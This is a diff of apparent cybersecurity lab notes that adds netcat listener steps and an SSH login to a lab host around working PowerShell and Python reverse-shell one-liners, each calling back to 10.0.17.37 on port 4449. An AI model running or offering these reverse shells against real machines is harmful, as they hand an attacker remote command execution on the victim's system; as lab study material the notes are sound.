@@ -79,6 +79,12 @@ The `-G` flag sends it as a GET request and `--data-urlencode` handles all the s
 
 ## Windows Powershell Reverse Shell in cmd
 
+### Start listener
+
+```bash
+nc -lvnp 4449
+```
+
 ```bash
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.37',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
@@ -104,7 +110,23 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.37',44
 
 ## Python reverse shell
 
+### Start listener 
+
+```bash
+nc -lvnp 4449
+```
+
+### SSH into rocky
+
+```bash
+ssh connor.mccracken@cyber.local@10.0.17.200
+```
+
+### Run this python reverse shell
+
 ```bash
 python3 -c 'import
 socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.37",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/bash","-i"])'
 ```
+
+<img width="1113" height="232" alt="image" src="https://github.com/user-attachments/assets/1b0f30e3-55f7-42bb-abaf-f225d7a91438" />
